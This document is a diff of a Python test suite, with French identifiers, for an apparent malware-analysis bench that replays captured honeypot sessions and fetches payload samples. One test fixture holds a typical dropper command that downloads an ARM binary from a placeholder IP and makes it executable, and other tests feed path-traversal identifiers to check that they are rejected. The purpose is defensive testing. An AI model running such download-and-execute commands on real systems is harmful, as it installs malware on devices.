@@ -28,11 +28,18 @@ SHA = hashlib.sha256(ELF).hexdigest()
 
 
 class FauxTransport:
-    def __init__(self, file, zips=None):
+    def __init__(self, file, zips=None, sessions=None, catalogue=None):
         self.f, self.zips, self.envois, self.tires = list(file), zips or {}, [], []
+        self.sessions, self.cat = sessions or {}, catalogue or {}
 
     def file(self):
-        return list(self.f)
+        return [x if isinstance(x, tuple) else ("echantillon", x) for x in self.f]
+
+    def session(self, ident):
+        return self.sessions[ident]
+
+    def catalogue(self):
+        return dict(self.cat)
 
     def echantillon(self, sha):
         self.tires.append(sha)
@@ -148,7 +155,7 @@ def test_transport_signe_chemin_exact(monkeypatch):
         vus.append(req)
         return R(json.dumps({"file": ["a" * 64, "zz"]}).encode() if req.full_url.endswith("/file") else b"{}")
     t = fb.Transport({"nom": "gk2", "adresse": "10.10.0.1"}, cle, ouvrir)
-    assert t.file() == ["a" * 64]
+    assert t.file() == [("echantillon", "a" * 64)]
     t.rapport(b'{"x":1}')
     for req, (m, ch) in zip(vus, (("GET", "/banc/file"), ("POST", "/banc/rapport"))):
         p = jwt.decode(req.get_header("Authorization")[7:], options={"verify_signature": False})
@@ -164,3 +171,101 @@ def test_conf(tmp_path):
     p.write_text('[analyse]\nnom = "gk2"\nadresse = "192.168.1.1"\n')
     assert fb.lire_conf(p) is None
     assert fb.lire_conf(tmp_path / "absent") is None
+
+
+# --- Analyseur automatique : sessions rejouées (#4574) ----------------------------------------------------------------
+IDENT = "20261208T084240Z-82e97bf1b520"
+CHARGE = b"\x7fELF" + b"\x02" * 60
+SHA_CHARGE = hashlib.sha256(CHARGE).hexdigest()
+
+
+def session_jsonl(cmds):
+    lignes = [{"t": "2026-12-08T08:42:40Z", "session": IDENT, "type": "debut", "decor": "arm6"}]
+    lignes += [{"t": "2026-12-08T08:42:41Z", "session": IDENT, "type": "commande", "commande": x} for x in cmds]
+    return "".join(json.dumps(x) + "\n" for x in lignes).encode()
+
+
+def faux_rejouer(c: Chemins, vus: dict):
+    def passer(entrant, chemins=None, catalogue=None, session=None):
+        assert entrant is None and session is not None
+        vus["session"] = Path(session).read_bytes()
+        vus["catalogue"] = sorted((p.name, p.read_bytes()) for p in Path(catalogue).iterdir()) if catalogue else []
+        ident = "20261208110000-0000abcd"
+        d = c.passages / ident
+        (d / "charges").mkdir(parents=True)
+        (d / "rapport.json").write_text(json.dumps({
+            "id": ident, "arch": "sh", "sha256": "0" * 64, "debut": "2026-12-08T11:00:00Z",
+            "fin": "2026-12-08T11:01:00Z", "echeance": False, "erreur": None, "fichiers": [],
+            "contacts": [{"ip": "x"}] * 3, "c2": [{"fichier": "x.arm7"}], "catalogue": [{"nom": "x.arm7"}],
+            "rejeu": {"session": IDENT, "decor": "arm6", "etapes": 2}}))
+        (d / "scenario.json").write_text(json.dumps({"etapes": [{"sortie": "abc"}, {"sortie": "é"}]}))
+        return d
+    return passer
+
+
+def test_session_rejouee_avec_catalogue_et_resume(c):
+    t = FauxTransport([("session", IDENT)], {SHA_CHARGE: zipae.ecrire([(SHA_CHARGE, CHARGE)])},
+                      {IDENT: session_jsonl(["cd /tmp", "wget http://198.51.100.7/x.arm7; chmod +x x.arm7"])},
+                      {"x.arm7": SHA_CHARGE, "y.mips": "1" * 64})
+    vus = {}
+    b = fb.tour(c, t, "gk6", faux_rejouer(c, vus))
+    assert b["etat"] == "passe" and b["session"] == IDENT and b["catalogue"] == 1
+    assert vus["catalogue"] == [("x.arm7", CHARGE)]          # seul le nom présent dans les commandes est tiré
+    assert t.tires == [SHA_CHARGE]
+    (env,) = t.envois
+    assert env["session"] == IDENT and "echantillon" not in env and h.valider(env["evenement"]) == []
+    assert env["resume"] == {"contacts": 3, "c2": 1, "catalogue": 1, "etapes": 2, "sortie_octets": 5}
+    assert not list((c.passages.parent / "entrants").iterdir())   # session et catalogue retirés
+
+
+def test_session_sans_commande_refusee_localement(c):
+    t = FauxTransport([("session", IDENT)], sessions={IDENT: session_jsonl([])})
+    assert fb.tour(c, t, "gk6", faux_rejouer(c, {}))["etat"] == "refuse"
+    assert fb._refuses(c) == {"s-" + IDENT: "session_invalide"}
+    assert fb.tour(c, t, "gk6", faux_rejouer(c, {}))["etat"] == "vide"
+
+
+def test_rapport_de_session_renvoye(c):
+    t = FauxTransport([("session", IDENT)], sessions={IDENT: session_jsonl(["id"])})
+
+    def echec(corps):
+        raise fb.Refus("HTTP 503")
+    t.rapport = echec
+    with pytest.raises(fb.Refus):
+        fb.tour(c, t, "gk6", faux_rejouer(c, {}))
+    t2 = FauxTransport([])
+    assert fb.tour(c, t2, "gk6", faux_rejouer(c, {}))["renvoyes"] == 1
+    assert t2.envois[0]["session"] == IDENT and t2.envois[0]["resume"]["etapes"] == 2
+
+
+def test_transport_file_typee_et_routes_session_catalogue():
+    cle = Ed25519PrivateKey.generate().private_bytes(serialization.Encoding.PEM, serialization.PrivateFormat.PKCS8,
+                                                      serialization.NoEncryption())
+    vus = []
+
+    class R:
+        def __init__(self, b):
+            self.b = b
+
+        def __enter__(self):
+            return self
+
+        def __exit__(self, *a):
+            return False
+
+        def read(self, n):
+            return self.b
+
+    reponses = {"/file": {"file": [{"type": "session", "id": IDENT}, {"type": "session", "id": "../x"},
+                                   {"type": "echantillon", "id": "b" * 64}, {"type": "autre", "id": "c" * 64}]},
+                "/catalogue": {"catalogue": {"x.arm7": SHA_CHARGE, "..": SHA_CHARGE, "y": "zz"}}}
+
+    def ouvrir(req, timeout):
+        vus.append(req.full_url)
+        cle_ = next((k for k in reponses if req.full_url.endswith(k)), None)
+        return R(json.dumps(reponses[cle_]).encode() if cle_ else b"jsonl")
+    t = fb.Transport({"nom": "gk2", "adresse": "10.10.0.1"}, cle, ouvrir)
+    assert t.file() == [("session", IDENT), ("echantillon", "b" * 64)]
+    assert t.catalogue() == {"x.arm7": SHA_CHARGE}
+    assert t.session(IDENT) == b"jsonl"
+    assert vus[-1].endswith(f"/banc/session/{IDENT}")
